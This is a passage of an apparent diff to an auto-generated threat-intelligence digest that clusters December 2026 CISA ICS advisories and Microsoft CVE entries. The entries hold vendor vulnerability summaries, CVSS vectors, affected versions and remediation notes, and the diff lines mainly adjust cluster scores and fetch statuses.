vulnerability in the dashboard export API. When an error occurs during OpenSearch Dashboard export, the endpoint returns the raw exception type and message directly to authenticated users, potentially disclosing implementation details such as operator-configured hostnames, service URLs, certificate information, or other internal configuration data. The affected functionality is accessible to users with dashboard read-access permissions. Malcolm v26.11.0 removes detailed exception information from client responses and restricts it to server-side debugging output. Read More 1 Affected Product CISA Malcolm <=v26.10.0 Product Status: known_affected Remediations Vendor fix These vulnerabilities have been addressed in Malcolm v26.11.0. Additional Metrics Relevant CWE: CWE-209 Generation of Error Message Containing Sensitive Information CVSS Version Base Score Base Severity Vector String 3.1 4.3 MEDIUM CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:L/I:N/A:N 4.0 5.3 MEDIUM CVSS:4.0/AV:N/AC:L/AT:N/PR:L/UI:N/VC:L/VI:N/VA:N/SC:N/SI:N/SA:N View CVE Details CVE-2026-129519 An authenticated attacker with access to the /extracted-files endpoint and the required role can exploit an improper NGINX regex match to redirect proxied requests to an attacker-controlled host and port. The vulnerable location configuration incorrectly treats dotted suffixes appended to /extracted-files as part of the proxied upstream hostname, enabling server-side request forgery (SSRF). Because authentication headers, cookies, and user identity headers are forwarded without being stripped, the attacker can cause sensitive credentials and user context information to be transmitted to the attacker-controlled destination. The issue stems from improper regex anchoring in the NGINX configuration and could allow credential exposure and unauthorized access to downstream services. Fixed in Malcolm v26.11.0. Read More 2 Affected Products CISA Malcolm <=v26.10.0 Product Status: known_affected Remediations Vendor fix These vulnerabilities have been addressed in Malcolm v26.11.0. CISA Malcolm <=v26.10.0 Product Status: known_affected Remediations Vendor fix These vulnerabilities have been addressed in Malcolm v26.11.0. Additional Metrics Relevant CWE: CWE-441 Unintended Proxy or Intermediary ('Confused Deputy') CVSS Version Base Score Base Severity Vector String 3.1 9.3 CRITICAL CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:H/I:H/A:N 4.0 9.3 CRITICAL CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:A/VC:H/VI:H/VA:N/SC:H/SI:H/SA:N View CVE Details CVE-2026-130431 Malcolm ships with TLS certificate verification disabled by default for Zeek threat-intelligence feed retrieval. When threat feeds are config
+```
+
+#### Corroborating sources (1)
+
+- **CISA Advisories** (government_authoritative)
+  - Title: CISA Malcolm
+  - Published: 2026-12-08T12:00:00+00:00
+  - Link: https://www.cisa.gov/news-events/ics-advisories/icsa-26-342-02
+  - Summary: View CSAF Summary Successful exploitation of this vulnerability could allow an attacker to read and write data, bypass login requirements, inject fabricated indicators, leak exception detail, or execute scripts. The following versions of CISA Malcolm are affected: Malcolm <=v26.10.0 (CVE-2026-117672, CVE-2026-129519, CVE-2026-130431, CVE-2026-131908, CVE-2026-133559, CVE-2026-133567, CVE-2026-134586, CVE-2026-134901, CVE-2026-140180, CVE-2026-140264) CVSS Vendor Equipment v3 9.3 CISA Malcolm 7 Vulnerabilities Generation of Error Message Containing Sensitive Information, Unintended Proxy or Intermediary ('Confused Deputy'), Improper Certificate Validation, Improper Neutralization of Input During Web Page Generation ('Cross-site Scripting'), Missing Authentication for Critical Function, Improper Limitation of a Pathname to a Restricted Directory ('Path Traversal'), Incorrect Authorization Background Critical Infrastructure Sectors: Energy, Information Technology, Water and Wastewater Sys
+
+### Cluster 6f1681434b — score 14
+
+- Title: Hitachi Energy RTU500 series CMU
+- Source: CISA Advisories (government_authoritative)
+- Published: 2026-12-08T12:00:00+00:00
+- Link: https://www.cisa.gov/news-events/ics-advisories/icsa-26-342-03
+- Fetch status: ok
+- Member count: 1
+- Corroborating source count: 1
+- Strong signals: CVE-2026-118370, CVE-2026-13137, CVE-2026-14569, CVE-2026-77214, CVE-2026-86143
+
+#### Cluster taxonomy (union across members)
+- threat_categories: ddos
+- affected_industries: critical_infrastructure, manufacturing_industrial
+- cve_ids: CVE-2026-118370, CVE-2026-13137, CVE-2026-14569, CVE-2026-77214, CVE-2026-86143
+- content_type: news_report
+- confidence_tier: tier_1_government
+
+#### Primary article taxonomy
+- threat_categories: ddos
+- affected_industries: critical_infrastructure, manufacturing_industrial
+- cve_ids: CVE-2026-118370, CVE-2026-77214, CVE-2026-14569, CVE-2026-13137, CVE-2026-86143
+- content_type: news_report
+- confidence_tier: tier_1_government
+
+#### Summary
+
+```
+View CSAF Summary Hitachi Energy is aware of vulnerabilities that affect RTU500 product versions listed in this document. These vulnerabilities if exploited can have impact on confidentiality, integrity and availability of the product. Please refer to the Recommended Immediate Actions for information about the mitigation/remediation. The following versions of Hitachi Energy RTU500 series CMU are affected: RTU500 series CMU Firmware vers:RTU500_series_CMU_Firmware/>=13.5.1|<=13.5.4, vers:RTU500_series_CMU_Firmware/>=13.6.1|<=13.6.3, vers:RTU500_series_CMU_Firmware/>=13.7.1|<=13.7.8, 13.8.1, vers:RTU500_series_CMU_Firmware/>=13.8.1|<=13.8.2, 13.9.1, vers:RTU500_series_CMU_Firmware/>=12.7.1|<=12.7.8, 13.8.2, 12.7.9, 13.9.2, 13.8.3 (CVE-2026-118370, CVE-2026-77214, CVE-2026-14569, CVE-2026-13137, CVE-2026-86143, CVE-2026-86139, CVE-2026-102633, CVE-2026-41080, CVE-2026-72522, CVE-2026-45186, CVE-2026-117610, CVE-2026-115506, CVE-2026-86138, CVE-2026-66046, CVE-2026-113351, CVE-2026-10765,
+```
+
+#### Full body
+
+```
+ICS Advisory Hitachi Energy RTU500 series CMU Release Date December 08, 2026 Alert Code ICSA-26-342-03 Related topics: Industrial Control System Vulnerabilities , Industrial Control Systems View CSAF Summary Hitachi Energy is aware of vulnerabilities that affect RTU500 product versions listed in this document. These vulnerabilities if exploited can have impact on confidentiality, integrity and availability of the product. Please refer to the Recommended Immediate Actions for information about the mitigation/remediation. The following versions of Hitachi Energy RTU500 series CMU are affected: RTU500 series CMU Firmware vers:RTU500_series_CMU_Firmware/>=13.5.1|<=13.5.4, vers:RTU500_series_CMU_Firmware/>=13.6.1|<=13.6.3, vers:RTU500_series_CMU_Firmware/>=13.7.1|<=13.7.8, 13.8.1, vers:RTU500_series_CMU_Firmware/>=13.8.1|<=13.8.2, 13.9.1, vers:RTU500_series_CMU_Firmware/>=12.7.1|<=12.7.8, 13.8.2, 12.7.9, 13.9.2, 13.8.3 (CVE-2026-118370, CVE-2026-77214, CVE-2026-14569, CVE-2026-13137, CVE-2026-86143, CVE-2026-86139, CVE-2026-102633, CVE-2026-41080, CVE-2026-72522, CVE-2026-45186, CVE-2026-117610, CVE-2026-115506, CVE-2026-86138, CVE-2026-66046, CVE-2026-113351, CVE-2026-10765, CVE-2026-124754) CVSS Vendor Equipment v3 8.2 Hitachi Energy RTU500 series CMU Firmware 11 Vulnerabilities Use After Free, Buffer Access with Incorrect Length Value, Use of Externally-Controlled Format String, NULL Pointer Dereference, Integer Overflow or Wraparound, Integer Coercion Error, Insufficient Entropy, Inefficient Algorithmic Complexity, Out-of-bounds Read, Missing Initialization of Resource, Improper Restriction of Recursive Entity References in DTDs ('XML Entity Expansion') Background Critical Infrastructure Sectors: Energy Countries/Areas Deployed: Worldwide Company Headquarters Location: Switzerland Vulnerabilities Expand All + CVE-2026-10765 RTU500 contains a denial-of-service vulnerability in its IEC 61850 MMS server implementation. A malicious user with access to the IEC 61850 interface can trigger improper handling of asynchronous control operations involving special response and timing criteria. This may result in access to invalid memory structures, leading to a software exception, loss of IEC 61850 communications, or device reboot. Read More 4 Affected Products RTU500 series CMU Firmware versions 13.5.1 – 13.5.4 Product Status: fixed, known_affected, recommended Remediations Vendor fix Fixed in version 13.9.1. Update to version 13.9.2 Mitigation Follow general mitigation factors/workarounds RTU500 series CMU Firmware versions 13.6.1 – 13.6.3 Product Status: fixed, known_affected, recommended Remediations Vendor fix Fixed in version 13.9.1. Update to version 13.9.2 Mitigation Follow general mitigation factors/workarounds RTU500 series CMU Firmware versions 13.7.1 – 13.7.8 Product Status: fixed, known_affected, recommended Remediations Vendor fix Fixed in version 13.9.1. Update to version 13.9.2 Mitigation Follow general mitigation factors/workarounds RTU500 series CMU Firmware version 13.8.1 Product Status: fixed, known_affected, recommended Remediations Vendor fix Update to CMU Firmware version 13.8.2 Additional Metrics Relevant CWE: CWE-416 Use After Free CVSS Version Base Score Base Severity Vector String 3.1 5.9 MEDIUM CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:N/I:N/A:H 4.0 8.2 HIGH CVSS:4.0/AV:N/AC:H/AT:N/PR:N/UI:N/VC:N/VI:N/VA:H/SC:N/SI:N/SA:N View CVE Details CVE-2026-13137 A stack-based buffer overflow vulnerability exists in multiple parsers of RTU500 components of User-management, REST resolver and SPA-Bus. Attacker-controlled input can influence the length of data copied into fixed-size stack buffers without proper bounds checking, which may result in memory corruption leading to denial-of-service condition. Read More 10 Affected Products RTU500 series CMU Firmware versions 13.5.1 – 13.5.4 Product Status: known_affected, recommended Remediations Mitigation Follow general mitigation factors/workarounds Vendor fix Update to CMU Firmware v
+```
+
+#### Corroborating sources (1)
+
+- **CISA Advisories** (government_authoritative)
+  - Title: Hitachi Energy RTU500 series CMU
+  - Published: 2026-12-08T12:00:00+00:00
+  - Link: https://www.cisa.gov/news-events/ics-advisories/icsa-26-342-03
+  - Summary: View CSAF Summary Hitachi Energy is aware of vulnerabilities that affect RTU500 product versions listed in this document. These vulnerabilities if exploited can have impact on confidentiality, integrity and availability of the product. Please refer to the Recommended Immediate Actions for information about the mitigation/remediation. The following versions of Hitachi Energy RTU500 series CMU are affected: RTU500 series CMU Firmware vers:RTU500_series_CMU_Firmware/>=13.5.1|<=13.5.4, vers:RTU500_series_CMU_Firmware/>=13.6.1|<=13.6.3, vers:RTU500_series_CMU_Firmware/>=13.7.1|<=13.7.8, 13.8.1, vers:RTU500_series_CMU_Firmware/>=13.8.1|<=13.8.2, 13.9.1, vers:RTU500_series_CMU_Firmware/>=12.7.1|<=12.7.8, 13.8.2, 12.7.9, 13.9.2, 13.8.3 (CVE-2026-118370, CVE-2026-77214, CVE-2026-14569, CVE-2026-13137, CVE-2026-86143, CVE-2026-86139, CVE-2026-102633, CVE-2026-41080, CVE-2026-72522, CVE-2026-45186, CVE-2026-117610, CVE-2026-115506, CVE-2026-86138, CVE-2026-66046, CVE-2026-113351, CVE-2026-10765,
+
+### Cluster e79d60da46 — score 14
+
+- Title: CEFALY Connected
+- Source: CISA Advisories (government_authoritative)
+- Published: 2026-12-08T12:00:00+00:00
+- Link: https://www.cisa.gov/news-events/ics-advisories/icsa-26-342-01
+- Fetch status: ok
+- Member count: 1
+- Corroborating source count: 1
+- Strong signals: CVE-2026-3414
+
+#### Cluster taxonomy (union across members)
+- threat_categories: phishing_social_eng
+- affected_industries: critical_infrastructure, healthcare, manufacturing_industrial
+- cve_ids: CVE-2026-3414
+- content_type: news_report
+- confidence_tier: tier_1_government
+
+#### Primary article taxonomy
+- threat_categories: phishing_social_eng
+- affected_industries: healthcare, critical_infrastructure, manufacturing_industrial
+- cve_ids: CVE-2026-3414
+- content_type: news_report
+- confidence_tier: tier_1_government
+
+#### Summary
+
+```
+View CSAF Summary Successful exploitation of this vulnerability could allow an attacker to either take control of the active connection or impersonate a legitimate device. The following versions of CEFALY Connected are affected: Connected vers:all/* (CVE-2026-3414) CVSS Vendor Equipment v3 8.1 CEFALY Connected 1 Vulnerability Use of Hard-coded Credentials Background Critical Infrastructure Sectors: Healthcare and Public Health Countries/Areas Deployed: North America, Europe, Australia Company Headquarters Location: Belgium Vulnerabilities CVE-2026-3414 CEFALY Connected uses a 6-digit Bluetooth pairing PIN that is unique to each device but does not change between pairing sessions. Under certain conditions, this could allow an unauthorized person nearby to interfere with communication between the device and the companion app. Read More 1 Affected Product CEFALY Connected vers:all/* Product Status: known_affected Remediations Vendor fix CEFALY has initiated a field action and distributed
+```
+
+#### Full body
+
+```
+ICS Advisory CEFALY Connected Release Date December 08, 2026 Alert Code ICSA-26-342-01 Related topics: Industrial Control System Vulnerabilities , Industrial Control Systems View CSAF Summary Successful exploitation of this vulnerability could allow an attacker to either take control of the active connection or impersonate a legitimate device. The following versions of CEFALY Connected are affected: Connected vers:all/* (CVE-2026-3414) CVSS Vendor Equipment v3 8.1 CEFALY Connected 1 Vulnerability Use of Hard-coded Credentials Background Critical Infrastructure Sectors: Healthcare and Public Health Countries/Areas Deployed: North America, Europe, Australia Company Headquarters Location: Belgium Vulnerabilities CVE-2026-3414 CEFALY Connected uses a 6-digit Bluetooth pairing PIN that is unique to each device but does not change between pairing sessions. Under certain conditions, this could allow an unauthorized person nearby to interfere with communication between the device and the companion app. Read More 1 Affected Product CEFALY Connected vers:all/* Product Status: known_affected Remediations Vendor fix CEFALY has initiated a field action and distributed a notification letter to direct-to-consumer (DTC) patients via email on November 2, 2026. Patients are instructed to request a replacement device through the online portal at www.cefaly.com/fieldaction or by calling 1-844-475-7100. Phone support is available Monday through Friday from 9:00 a.m. to 10:00 p.m. ET, and Saturday through Sunday from 10:00 a.m. to 4:00 p.m. ET. CEFALY requests that patients submit replacement requests through the portal rather than by email. Patients may select either the "Request Replacement Online" or "Request Replacement By Mail" option, as appropriate. CEFALY will track acknowledgments and replacement requests received through the portal, phone, email, and mail channels. Additional Metrics Relevant CWE: CWE-798 Use of Hard-coded Credentials CVSS Version Base Score Base Severity Vector String 3.1 8.1 HIGH CVSS:3.1/AV:A/AC:L/PR:N/UI:N/S:U/C:N/I:H/A:H 4.0 7.2 HIGH CVSS:4.0/AV:A/AC:L/AT:N/PR:N/UI:N/VC:N/VI:H/VA:H/SC:N/SI:N/SA:N View CVE Details Acknowledgments A.C. Buglione reported this vulnerability to CISA. Recommended Practices CISA recommends users take defensive measures to minimize the risk of exploitation of these vulnerabilities. Minimize network exposure for all control system devices and/or systems, ensuring they are not accessible from the internet . Locate control system networks and remote devices behind firewalls and isolating them from business networks. When remote access is required, use more secure methods, such as Virtual Private Networks (VPNs), recognizing VPNs may have vulnerabilities and should be updated to the most current version available. Also recognize VPN is only as secure as the connected devices. CISA reminds organizations to perform proper impact analysis and risk assessment prior to deploying defensive measures. CISA also provides a section for control systems security recommended practices on the ICS webpage on cisa.gov/ics . Several CISA products detailing cyber defense best practices are available for reading and download, including Improving Industrial Control Systems Cybersecurity with Defense-in-Depth Strategies . CISA encourages organizations to implement recommended cybersecurity strategies for proactive defense of ICS assets . Additional mitigation guidance and recommended practices are publicly available on the ICS webpage at cisa.gov/ics in the technical information paper, ICS-TIP-12-146-01B--Targeted Cyber Intrusion Detection and Mitigation Strategies . Organizations observing suspected malicious activity should follow established internal procedures and report findings to CISA for tracking and correlation against other incidents. CISA also recommends users take the following measures to protect themselves from social engineering attacks: Do not click web links or open attachments in unsolicited email
+```
+
+#### Corroborating sources (1)
+
+- **CISA Advisories** (government_authoritative)
+  - Title: CEFALY Connected
+  - Published: 2026-12-08T12:00:00+00:00
+  - Link: https://www.cisa.gov/news-events/ics-advisories/icsa-26-342-01
+  - Summary: View CSAF Summary Successful exploitation of this vulnerability could allow an attacker to either take control of the active connection or impersonate a legitimate device. The following versions of CEFALY Connected are affected: Connected vers:all/* (CVE-2026-3414) CVSS Vendor Equipment v3 8.1 CEFALY Connected 1 Vulnerability Use of Hard-coded Credentials Background Critical Infrastructure Sectors: Healthcare and Public Health Countries/Areas Deployed: North America, Europe, Australia Company Headquarters Location: Belgium Vulnerabilities CVE-2026-3414 CEFALY Connected uses a 6-digit Bluetooth pairing PIN that is unique to each device but does not change between pairing sessions. Under certain conditions, this could allow an unauthorized person nearby to interfere with communication between the device and the companion app. Read More 1 Affected Product CEFALY Connected vers:all/* Product Status: known_affected Remediations Vendor fix CEFALY has initiated a field action and distributed
+
+### Cluster b890778327 — score 14
+
+- Title: Siemens Mendix Runtime
+- Source: CISA Advisories (government_authoritative)
+- Published: 2026-12-08T12:00:00+00:00
+- Link: https://www.cisa.gov/news-events/ics-advisories/icsa-26-342-09
+- Fetch status: ok
+- Member count: 1
+- Corroborating source count: 1
+- Strong signals: CVE-2026-135278
+
+#### Cluster taxonomy (union across members)
+- affected_industries: critical_infrastructure, manufacturing_industrial
+- cve_ids: CVE-2026-135278
+- content_type: news_report
+- confidence_tier: tier_1_government
+
+#### Primary article taxonomy
+- affected_industries: critical_infrastructure, manufacturing_industrial
+- cve_ids: CVE-2026-135278
+- content_type: news_report
+- confidence_tier: tier_1_government
+
+#### Summary
+
+```
+View CSAF Summary The products listed below contain a session management vulnerability that could allow a deactivated user to continue using an existing session to access and modify data within their previously granted permissions. Siemens has released new versions for several affected products and recommends to update to the latest versions. Siemens is preparing further fixes and recommends mitigations for products where fixes are not or not yet available. The following versions of Siemens Mendix Runtime are affected: Mendix Runtime V10 vers:all/* (CVE-2026-135278) Mendix Runtime V11 vers:intdot/<11.17.0 (CVE-2026-135278) Mendix Runtime V11.12 vers:intdot/<11.12.9 (CVE-2026-135278) Mendix Runtime V11.6 vers:all/* (CVE-2026-135278) Mendix Runtime V9 vers:intdot/<9.24.45 (CVE-2026-135278) CVSS Vendor Equipment v3 5.4 Siemens Mendix Runtime V10 1 Vulnerability Insufficient Session Expiration Background Critical Infrastructure Sectors: Critical Manufacturing, Energy Countries/Areas Deploy
+```
+
+#### Full body
+
+```
+ICS Advisory Siemens Mendix Runtime Release Date December 08, 2026 Alert Code ICSA-26-342-09 Related topics: Industrial Control System Vulnerabilities , Industrial Control Systems View CSAF Summary The products listed below contain a session management vulnerability that could allow a deactivated user to continue using an existing session to access and modify data within their previously granted permissions. Siemens has released new versions for several affected products and recommends to update to the latest versions. Siemens is preparing further fixes and recommends mitigations for products where fixes are not or not yet available. The following versions of Siemens Mendix Runtime are affected: Mendix Runtime V10 vers:all/* (CVE-2026-135278) Mendix Runtime V11 vers:intdot/<11.17.0 (CVE-2026-135278) Mendix Runtime V11.12 vers:intdot/<11.12.9 (CVE-2026-135278) Mendix Runtime V11.6 vers:all/* (CVE-2026-135278) Mendix Runtime V9 vers:intdot/<9.24.45 (CVE-2026-135278) CVSS Vendor Equipment v3 5.4 Siemens Mendix Runtime V10 1 Vulnerability Insufficient Session Expiration Background Critical Infrastructure Sectors: Critical Manufacturing, Energy Countries/Areas Deployed: Worldwide Company Headquarters Location: Germany Vulnerabilities CVE-2026-135278 Affected versions of Mendix Runtime do not end existing sessions when a user account is set to inactive. The account state is checked at sign-in, but not on later requests made with a session that already exists. A user who is deactivated while signed in can keep using that session for as long as the client keeps it alive. This could allow an authenticated remote attacker to read and change data within previous permissions for a persistent session. Read More 5 Affected Products Mendix Runtime V10 Product Status: known_affected Remediations None available Currently no fix is available Mendix Runtime V11 < V11.17.0 Product Status: known_affected Remediations Vendor fix Update to V11.17.0 or later version Mendix Runtime V11.12 < V11.12.9 Product Status: known_affected Remediations Vendor fix Update to V11.12.9 or later version Mendix Runtime V11.6 Product Status: known_affected Remediations None available Currently no fix is available Mendix Runtime V9 < V9.24.45 Product Status: known_affected Remediations Vendor fix Update to V9.24.45 or later version Additional Metrics Relevant CWE: CWE-613 Insufficient Session Expiration CVSS Version Base Score Base Severity Vector String 3.1 5.4 MEDIUM CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:L/I:L/A:N View CVE Details Acknowledgments Siemens ProductCERT reported this vulnerability to CISA. General Recommendations As a general security measure, Siemens strongly recommends to protect network access to devices with appropriate mechanisms. In order to operate the devices in a protected IT environment, Siemens recommends to configure the environment according to Siemens' operational guidelines for Industrial Security (Download: https://www.siemens.com/cert/operational-guidelines-industrial-security), and to follow the recommendations in the product manuals. Additional information on Industrial Security by Siemens can be found at: https://www.siemens.com/industrialsecurity Additional Resources For further inquiries on security vulnerabilities in Siemens products and solutions, please contact the Siemens ProductCERT: https://www.siemens.com/cert/advisories Terms of Use The use of Siemens Security Advisories is subject to the terms and conditions listed on: https://www.siemens.com/productcert/terms-of-use. Recommended Practices CISA recommends users take defensive measures to minimize the risk of exploitation of these vulnerabilities. Minimize network exposure for all control system devices and/or systems, ensuring they are not accessible from the internet . Locate control system networks and remote devices behind firewalls and isolating them from business networks. When remote access is required, use more secure methods, such as Virtual Private Networks (VPNs), re
+```
+
+#### Corroborating sources (1)
+
+- **CISA Advisories** (government_authoritative)
+  - Title: Siemens Mendix Runtime
+  - Published: 2026-12-08T12:00:00+00:00
+  - Link: https://www.cisa.gov/news-events/ics-advisories/icsa-26-342-09
+  - Summary: View CSAF Summary The products listed below contain a session management vulnerability that could allow a deactivated user to continue using an existing session to access and modify data within their previously granted permissions. Siemens has released new versions for several affected products and recommends to update to the latest versions. Siemens is preparing further fixes and recommends mitigations for products where fixes are not or not yet available. The following versions of Siemens Mendix Runtime are affected: Mendix Runtime V10 vers:all/* (CVE-2026-135278) Mendix Runtime V11 vers:intdot/<11.17.0 (CVE-2026-135278) Mendix Runtime V11.12 vers:intdot/<11.12.9 (CVE-2026-135278) Mendix Runtime V11.6 vers:all/* (CVE-2026-135278) Mendix Runtime V9 vers:intdot/<9.24.45 (CVE-2026-135278) CVSS Vendor Equipment v3 5.4 Siemens Mendix Runtime V10 1 Vulnerability Insufficient Session Expiration Background Critical Infrastructure Sectors: Critical Manufacturing, Energy Countries/Areas Deploy
+
+### Cluster 6c12967f88 — score 14
 
 - Title: CVE-2026-145696 Windows Host Guardian Service Tampering Vulnerability
 - Source: Microsoft Security Update Guide (vendor_security_advisories)
@@ -3117,7 +3771,7 @@ You need to enable JavaScript to run this app.
   - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-145696
   - Summary: Execution with unnecessary privileges in Windows Host Guardian Service allows an authorized attacker to perform tampering locally.
 
-### Cluster 4447789bf9 — score 15
+### Cluster 4447789bf9 — score 14
 
 - Title: CVE-2026-145697 Windows Storage Information Disclosure Vulnerability
 - Source: Microsoft Security Update Guide (vendor_security_advisories)
@@ -3158,7 +3812,7 @@ You need to enable JavaScript to run this app.
   - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-145697
   - Summary: Out-of-bounds read in Windows Storage allows an authorized attacker to disclose information locally.
 
-### Cluster 2f20231c43 — score 15
+### Cluster 2f20231c43 — score 14
 
 - Title: CVE-2026-145698 Windows Update Stack Elevation of Privilege Vulnerability
 - Source: Microsoft Security Update Guide (vendor_security_advisories)
@@ -3199,7 +3853,7 @@ You need to enable JavaScript to run this app.
   - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-145698
   - Summary: Use after free in Windows Update Stack allows an authorized attacker to elevate privileges locally.
 
-### Cluster a45d130cf3 — score 15
+### Cluster a45d130cf3 — score 14
 
 - Title: CVE-2026-109458 Windows Parental Controls Elevation of Privilege Vulnerability
 - Source: Microsoft Security Update Guide (vendor_security_advisories)
@@ -3240,7 +3894,7 @@ You need to enable JavaScript to run this app.
   - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-109458
   - Summary: Out-of-bounds read in Windows Parental Controls allows an authorized attacker to elevate privileges locally.
 
-### Cluster ac30c0b4ae — score 15
+### Cluster ac30c0b4ae — score 14
 
 - Title: CVE-2026-58648 Microsoft SQL Server Denial of Service Vulnerability
 - Source: Microsoft Security Update Guide (vendor_security_advisories)
@@ -3283,7 +3937,7 @@ You need to enable JavaScript to run this app.
   - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-58648
   - Summary: Uncontrolled resource consumption in SQL Server allows an authorized attacker to deny service over a network.
 
-### Cluster 1cb891a4c3 — score 15
+### Cluster 1cb891a4c3 — score 14
 
 - Title: CVE-2026-125568 Microsoft Defender for Identity Denial of Service Vulnerability
 - Source: Microsoft Security Update Guide (vendor_security_advisories)
@@ -3328,7 +3982,7 @@ You need to enable JavaScript to run this app.
   - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-125568
   - Summary: Uncontrolled recursion in Microsoft Defender for Identity allows an unauthorized attacker to deny service over a network.
 
-### Cluster 73aaefb3ea — score 15
+### Cluster 73aaefb3ea — score 14
 
 - Title: CVE-2026-135333 Microsoft Office SharePoint Elevation of Privilege Vulnerability
 - Source: Microsoft Security Update Guide (vendor_security_advisories)
@@ -3371,7 +4025,7 @@ You need to enable JavaScript to run this app.
   - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-135333
   - Summary: Improper neutralization of input during web page generation (cross-site scripting) in Microsoft Office SharePoint allows an authorized attacker to elevate privileges over a network.
 
-### Cluster 1a386af9e0 — score 15
+### Cluster 1a386af9e0 — score 14
 
 - Title: CVE-2026-134145 PowerShellGet Elevation of Privilege Vulnerability
 - Source: Microsoft Security Update Guide (vendor_security_advisories)
@@ -3412,7 +4066,7 @@ You need to enable JavaScript to run this app.
   - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-134145
   - Summary: Improper control of generation of code ('code injection') in PowerShellGet allows an authorized attacker to elevate privileges locally.
 
-### Cluster 8f98bfe156 — score 15
+### Cluster 8f98bfe156 — score 14
 
 - Title: CVE-2026-134146 Windows Remote Access Connection Manager Information Disclosure Vulnerability
 - Source: Microsoft Security Update Guide (vendor_security_advisories)
@@ -3453,7 +4107,7 @@ You need to enable JavaScript to run this app.
   - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-134146
   - Summary: Exposure of sensitive system information to an unauthorized control sphere in Windows Remote Access Connection Manager allows an authorized attacker to disclose information locally.
 
-### Cluster 3c21b3ff3b — score 15
+### Cluster 3c21b3ff3b — score 14
 
 - Title: CVE-2026-134147 Windows Smart Card Elevation of Privilege Vulnerability
 - Source: Microsoft Security Update Guide (vendor_security_advisories)
@@ -3494,7 +4148,7 @@ You need to enable JavaScript to run this app.
   - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-134147
   - Summary: Heap-based buffer overflow in Windows Smart Card allows an authorized attacker to elevate privileges with a physical attack.
 
-### Cluster eb64e0b1ce — score 15
+### Cluster eb64e0b1ce — score 14
 
 - Title: CVE-2026-134150 Microsoft Local Security Authority (LSA) Server Elevation of Privilege Vulnerability
 - Source: Microsoft Security Update Guide (vendor_security_advisories)
@@ -3535,13 +4189,13 @@ You need to enable JavaScript to run this app.
   - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-134150
   - Summary: Improper access control in Microsoft Local Security Authority Server (lsasrv) allows an authorized attacker to elevate privileges over a network.
 
-### Cluster 837ce02b22 — score 15
+### Cluster 837ce02b22 — score 14
 
 - Title: CVE-2026-134151 Windows Secure Socket Tunneling Protocol (SSTP) Denial of Service Vulnerability
 - Source: Microsoft Security Update Guide (vendor_security_advisories)
 - Published: 2026-12-08T16:00:00+00:00
 - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-134151
-- Fetch status: ok
+- Fetch status: not_attempted
 - Member count: 2
 - Corroborating source count: 1
 - Strong signals: CVE-2026-134151
@@ -3564,12 +4218,6 @@ You need to enable JavaScript to run this app.
 Missing release of resource after effective lifetime in Windows Secure Socket Tunneling Protocol (SSTP) allows an unauthorized attacker to deny service over a network.
 ```
 
-#### Full body
-
-```
-You need to enable JavaScript to run this app.
-```
-
 #### Corroborating sources (1)
 
 - **Microsoft Security Update Guide** (vendor_security_advisories)
@@ -3578,13 +4226,13 @@ You need to enable JavaScript to run this app.
   - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-134151
   - Summary: Missing release of resource after effective lifetime in Windows Secure Socket Tunneling Protocol (SSTP) allows an unauthorized attacker to deny service over a network.
 
-### Cluster 91a3f4e7a0 — score 15
+### Cluster 91a3f4e7a0 — score 14
 
 - Title: CVE-2026-134152 Windows Active Directory Lightweight Directory Services Elevation of Privilege Vulnerability
 - Source: Microsoft Security Update Guide (vendor_security_advisories)
 - Published: 2026-12-08T16:00:00+00:00
 - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-134152
-- Fetch status: ok
+- Fetch status: not_attempted
 - Member count: 1
 - Corroborating source count: 1
 - Strong signals: CVE-2026-134152
@@ -3605,12 +4253,6 @@ You need to enable JavaScript to run this app.
 Improper restriction of communication channel to intended endpoints in Windows Active Directory Lightweight Directory Services allows an authorized attacker to elevate privileges locally.
 ```
 
-#### Full body
-
-```
-You need to enable JavaScript to run this app.
-```
-
 #### Corroborating sources (1)
 
 - **Microsoft Security Update Guide** (vendor_security_advisories)
@@ -3619,13 +4261,13 @@ You need to enable JavaScript to run this app.
   - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-134152
   - Summary: Improper restriction of communication channel to intended endpoints in Windows Active Directory Lightweight Directory Services allows an authorized attacker to elevate privileges locally.
 
-### Cluster 3d7222d066 — score 15
+### Cluster 3d7222d066 — score 14
 
 - Title: CVE-2026-134156 Windows App Client for Windows Desktop Denial of Service Vulnerability
 - Source: Microsoft Security Update Guide (vendor_security_advisories)
 - Published: 2026-12-08T16:00:00+00:00
 - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-134156
-- Fetch status: ok
+- Fetch status: not_attempted
 - Member count: 1
 - Corroborating source count: 1
 - Strong signals: CVE-2026-134156
@@ -3648,12 +4290,6 @@ You need to enable JavaScript to run this app.
 Concurrent execution using shared resource with improper synchronization ('race condition') in Windows Remote Desktop Services allows an authorized attacker to deny service over a network.
 ```
 
-#### Full body
-
-```
-You need to enable JavaScript to run this app.
-```
-
 #### Corroborating sources (1)
 
 - **Microsoft Security Update Guide** (vendor_security_advisories)
@@ -3662,13 +4298,13 @@ You need to enable JavaScript to run this app.
   - Link: https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-134156
   - Summary: Concurrent execution using shared resource with improper synchronization ('race condition') in Windows Remote Desktop Services allows an authorized attacker to deny service over a network.
 
-### Cluster 9f2616088c — score 15
+### Cluster 9f2616088c — score 14
 
 - Title: CVE-2026-134157 Windows Image Acquisition Elevation of Privilege Vulnerability
 - Source: Microsoft Security Update Guide (vendor_security_advisories)
